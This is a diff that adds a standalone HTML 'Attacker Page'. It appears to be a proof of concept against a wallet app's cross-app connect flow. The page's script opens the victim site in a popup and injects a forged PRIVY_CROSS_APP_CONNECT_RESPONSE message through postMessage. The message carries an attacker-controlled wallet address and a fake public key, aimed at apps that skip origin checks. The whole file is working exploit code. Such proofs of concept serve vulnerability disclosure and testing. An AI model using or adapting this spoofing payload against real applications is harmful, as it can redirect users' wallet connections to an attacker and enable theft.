@@ -1,0 +1,48 @@
+<!doctype html>
+<html>
+  <head>
+    <title>Attacker Page</title>
+  </head>
+  <body style="font-family: monospace; padding: 20px">
+    <h2>Attacker Page</h2>
+
+    <input id="victim-url" value="http://localhost:3000" style="width: 300px" />
+    <br /><br />
+    <button id="btn-open">Open Victim Page</button>
+    <button id="btn-spoof">Inject Fake Wallet</button>
+    <pre id="log"></pre>
+
+    <script>
+      var log = document.getElementById("log");
+      function print(msg) {
+        log.textContent += msg + "\n";
+      }
+      var victim = null;
+
+      document.getElementById("btn-open").onclick = function () {
+        var url = document.getElementById("victim-url").value;
+        victim = window.open(url, "victim", "width=700,height=600");
+        print("Opened victim at " + url);
+      };
+
+      document.getElementById("btn-spoof").onclick = function () {
+        if (!victim) {
+          print("open victim");
+          return;
+        }
+
+        var payload = {
+          type: "PRIVY_CROSS_APP_CONNECT_RESPONSE",
+          address: "0xDEAD000000000000000000000000000000000000",
+          providerPublicKey: btoa("attacker-fake-public-key-bytes"),
+          exp: Date.now() + 14 * 24 * 60 * 60 * 1000,
+        };
+
+        victim.postMessage(payload, "*");
+        print("sent PRIVY_CROSS_APP_CONNECT_RESPONSE");
+        print("  address: " + payload.address);
+        print("  from origin: " + location.origin);
+      };
+    </script>
+  </body>
+</html>
